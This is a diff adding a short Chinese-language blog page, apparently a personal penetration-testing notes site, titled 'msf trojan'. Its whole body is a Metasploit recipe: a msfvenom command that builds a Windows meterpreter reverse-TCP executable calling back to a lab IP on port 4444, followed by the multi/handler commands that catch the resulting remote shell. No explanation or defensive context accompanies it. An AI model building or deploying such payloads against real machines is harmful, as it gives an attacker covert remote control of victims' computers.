@@ -1,0 +1,27 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>msf木马 - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>msf木马</h1><div class="meta">2022-05-12<span class="tag">渗透测试</span><span class="tag">msf</span></div><pre><code class="language-markdown">
+root@kali:~# msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.44.128 LPORT=4444 -f exe &gt; shell.exe
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set lhost 192.168.44.128
+set lport 4444
+exploit
+</code></pre><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
